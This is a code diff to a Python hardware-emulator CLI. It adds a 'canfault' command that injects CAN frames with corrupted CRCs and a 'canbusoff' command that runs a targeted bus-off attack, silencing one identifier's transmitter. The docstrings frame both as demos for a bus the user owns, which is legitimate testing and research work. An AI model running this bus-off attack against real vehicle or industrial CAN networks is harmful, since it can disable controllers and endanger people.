@@ -141,6 +141,63 @@ def cmd_can(h, args, bitrate=500_000):
     return False
 
 
+def cmd_canfault(h, args):
+    """Inject a frame with a deliberately wrong CRC: every receiver rejects it and emits an error
+    frame. A misbehaving-device demo for a bus you own (can_fault.pio)."""
+    from pemu.can import Frame, tx_words
+    fault = program('can_fault', 0)
+    bit = CLK_HZ // args.bitrate
+    cfg = EngineConfig(serial=True, monitor=True, out_base=6, out_cnt=1, set_base=6, set_cnt=1,
+                       in_base=6, jmp_pin=6, resync_pin=6, resync_edge=1, bt_period=bit,
+                       bt_point=bit * 3 // 4, stuff_n=5, crc_poly=0x4599, crc_width=15,
+                       out_shr=True, in_shr=True, autopull=True, autopush=True)
+    h.write(R.CTRL, 0)
+    h.load(0, cfg.for_program(fault), fault)
+    h.write(R.PIN_OD, 0x40)
+    h.write(R.EVENTS, 0)
+    h.write(R.CTRL, 0x1)
+    f = Frame(args.id, args.text.encode()[:8])
+    h.write(R.TXF(0), tx_words(f, corrupt_crc=True))   # one burst; bit 31 inverts the CRC
+    for _ in range(200):
+        if h.read(R.EVENTS) & 6:
+            break
+        time.sleep(0.005)
+    ev = h.read(R.EVENTS)
+    print(f'sent id 0x{f.ident:03x} with a corrupted CRC at {args.bitrate // 1000} kbit/s on J3 pin 9')
+    print('a conforming receiver (PCAN) should reject it and raise an error frame; '
+          + ('bus signalled an error (no ACK/bit error)' if ev & 4 else 'frame was ACKed' if ev & 2 else 'no response yet'))
+    return bool(ev & 6)
+
+
+def cmd_canbusoff(h, args):
+    """Targeted bus-off attack (can_busoff.pio): drive dominant over one identifier's frames until
+    its transmitter goes bus-off. Only on a bus you own; other identifiers are left untouched."""
+    from pemu import canattack
+    busoff = program('can_busoff', 0)
+    h.write(R.CTRL, 0)
+    h.load(0, canattack.config(CLK_HZ, args.bitrate, 6).for_program(busoff), busoff)
+    h.write(R.PIN_OD, 0x40)
+    h.write(R.EVENTS, 0)
+    link = h.link
+    link.stream_on(1)
+    h.write(R.CTRL, 0x1)
+    h.send(0, [canattack.target_word(args.id), args.hold])
+    print(f'attacking ID 0x{args.id:03x} on J3 pin 9 at {args.bitrate // 1000} kbit/s, '
+          f'dominant hold {args.hold + 1} bits')
+    print('watch the victim on PCAN: error-active -> error-passive (16 hits) -> bus-off (32 hits); '
+          'frames with other IDs pass untouched')
+    hits, end = [], time.time() + args.seconds
+    while time.time() < end:
+        for e, t in link.poll_stream(0.05):
+            if e == 0:
+                hits.append(t)
+                print(f'  hit {len(hits):2d}: dominant injected over ID 0x{args.id:03x}, start-of-frame TIME {t}')
+    link.stream_on(0)
+    h.write(R.CTRL, 0)
+    print(f'{len(hits)} frames attacked')
+    return len(hits) > 0
+
+
 def cmd_swd(h, args):
     import asyncio
     from pemu import swd
@@ -721,6 +778,16 @@ def main():
     u.add_argument('text', nargs='?', default='hello rover')
     c = sub.add_parser('can')
     c.add_argument('text', nargs='?', default='rover!')
+    hexid = lambda s: int(s, 0)
+    p = sub.add_parser('canfault')
+    p.add_argument('text', nargs='?', default='bad!')
+    p.add_argument('--id', type=hexid, default=0x0A5)
+    p.add_argument('--bitrate', type=int, default=250_000)
+    p = sub.add_parser('canbusoff')
+    p.add_argument('--id', type=hexid, default=0x123, help='target identifier to force bus-off')
+    p.add_argument('--hold', type=int, default=5, help='dominant bits driven = hold + 1')
+    p.add_argument('--bitrate', type=int, default=250_000)
+    p.add_argument('--seconds', type=float, default=20)
     sub.add_parser('swd')
     p = sub.add_parser('detect')
     p.add_argument('--pin', default='ui7')
